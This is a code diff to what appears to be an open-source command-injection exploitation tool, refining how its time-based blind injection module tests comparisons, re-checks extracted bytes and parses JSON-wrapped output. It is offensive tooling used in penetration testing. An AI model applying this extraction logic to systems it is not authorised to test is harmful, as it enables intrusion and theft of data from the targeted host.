@@ -357,7 +357,7 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
   # than by a threshold: the payload's own work counts for seconds of its own on a slow target.
   # Where the two are indistinguishable, every comparison reads as true and the search would settle
   # on '--maxlen' and then extract that many characters of noise.
-  def _oracle_holds():
+  def _oracle_holds(rounds=settings.FALSE_POSITIVE_RETRIES):
     # How long the target takes to answer a question about the output's length.
     def _probe_time(candidate):
       if technique == settings.INJECTION_TECHNIQUE.TIME_BASED:
@@ -373,7 +373,7 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
 
     impossible = settings.UNREACHABLE_OUTPUT_LENGTH
     cannot_hold = must_hold = None
-    for _ in range(settings.FALSE_POSITIVE_RETRIES):
+    for _ in range(rounds):
       try:
         cannot_hold = _probe_time(impossible)
         must_hold = _probe_time(int(minlen))
@@ -407,6 +407,15 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
       checks.handle_exploitation_interrupt(filename, url)
       return None
     return checks.time_related_shell(exec_time, timesec)
+
+  # Whether the length can be asked about without a '<', where the target waits for a condition written without one.
+  def _comparison_changed():
+    if settings.COMPARED_BY_DIVISION or technique != settings.INJECTION_TECHNIQUE.TIME_BASED or interpreter or \
+       menu.options.eval_sink or settings.TARGET_OS == settings.OS.WINDOWS:
+      return False
+    settings.COMPARED_BY_DIVISION = True
+    settings.COMPARED_BY_DIVISION = _oracle_holds(rounds=1)
+    return settings.COMPARED_BY_DIVISION
 
   # Whether the answers can still be told apart while several requests are in flight - asked of the
   # target rather than inferred from a model of it. One probe whose condition cannot hold, and so
@@ -476,8 +485,14 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
     debug_msg = "Checking that a delayed answer can be told apart from an ordinary one."
     settings.print_data_to_stdout(settings.print_debug_msg(debug_msg))
 
-  if not _oracle_holds():
-    if _delay_still_observable():
+  answers_told_apart = _oracle_holds()
+  if not answers_told_apart:
+    delay_observable = _delay_still_observable()
+    answers_told_apart = bool(delay_observable) and _comparison_changed()
+    if answers_told_apart:
+      _drop_threads_if_timing_unsafe()
+  if not answers_told_apart:
+    if delay_observable:
       # The delay is there for a condition that does not ask about the output, and gone for every
       # one that does - so the command answered nothing, and there is no length to look for.
       err_msg = "The '" + str(cmd) + "' command produced no output on the target."
@@ -786,6 +801,17 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
       _save_progress()
       checks.handle_exploitation_interrupt(filename, url)
 
+    # Whether the first byte's reading can be put to the test, against a byte that is known.
+    testable = technique == settings.INJECTION_TECHNIQUE.TIME_BASED and checks.ordinal_readable_through_od(interpreter)
+
+    def _reading_changed():
+      def _is_the_byte(command, ordinal):
+        payload = payloads.get_char(separator, command, 1, ordinal, timesec, http_request_method, operator="-eq")
+        settings.USER_APPLIED_CMD = cmd
+        exec_time = requests.perform_injection(prefix, suffix, whitespace, payload, vuln_parameter, http_request_method, url)[0]
+        return checks.time_related_shell(exec_time, timesec)
+      return checks.ordinal_reading_changed(_is_the_byte)
+
     # Resolve one character of the output, by halving the range its value lies in.
     def _bisect_once(num_of_chars, char_pool):
       nonlocal timesec
@@ -926,6 +952,8 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
         return (lo, True) if lo > floor else (None, True)
 
       ascii_char, from_full_range = _bisect_chars()
+      if testable and num_of_chars == 1 and checks.ordinal_in_doubt(ascii_char) and _reading_changed():
+        ascii_char, from_full_range = _bisect_chars()
 
       """
       A position that produced no delay anywhere is the case the escalation below exists for: the
@@ -1111,6 +1139,10 @@ def time_related_injection(separator, maxlen, TAG, cmd, prefix, suffix, whitespa
     conn_error_positions = set()
     # Asked once already in do_time_related_process(), before this ever runs.
     threaded = retrieval_concurrency() > 1
+    # Asked beforehand where the bytes are read together, since they are all read the one way.
+    if threaded and testable:
+      _reading_changed()
+      testable = False
     if not threaded:
       remaining = positions_to_extract
       while remaining:
@@ -1783,6 +1815,7 @@ def injection_test_results(response, TAG, randvcalc, technique, payload=None):
       shell = re.findall(r"" + TAG + TAG + TAG, html_data)
     else:
       shell = re.findall(r"" + TAG + str(randvcalc) + TAG  + TAG, html_data)
+    settings.PRINTED_ESCAPE_LEFT = bool(shell) and checks.printed_escape_left(html_data, shell[0])
     if len(shell) > 1:
       shell = shell[0]
   else:
@@ -1906,8 +1939,10 @@ def injection_results(response, TAG, cmd, technique, url, OUTPUT_TEXTFILE, times
       except Exception:
         as_received = ""
       read_as_received = isinstance(as_received, str) and (TAG + TAG) in as_received
+      from_json = None
       if read_as_received:
-        html_data = as_received
+        from_json = checks.json_strings_holding(as_received, TAG + TAG)
+        html_data = as_received if from_json is None else from_json
       """
       Every line break stood in for, rather than thrown away.
 
@@ -1947,7 +1982,7 @@ def injection_results(response, TAG, cmd, technique, url, OUTPUT_TEXTFILE, times
         # Clear junks
         shell = [tags.replace(TAG + TAG , settings.SINGLE_WHITESPACE) for tags in shell]
         # A JSON string writes a slash as '\/'; anywhere else that is what the output itself said.
-        if not read_as_received or "json" in str(response.info().get(settings.CONTENT_TYPE) or "").lower():
+        if not read_as_received or from_json is None and "json" in str(response.info().get(settings.CONTENT_TYPE) or "").lower():
           shell = [backslash.replace(r"\/","/") for backslash in shell]
         # The output's own line breaks, back where they were and as what they were.
         for sequence, mark in page_marks:
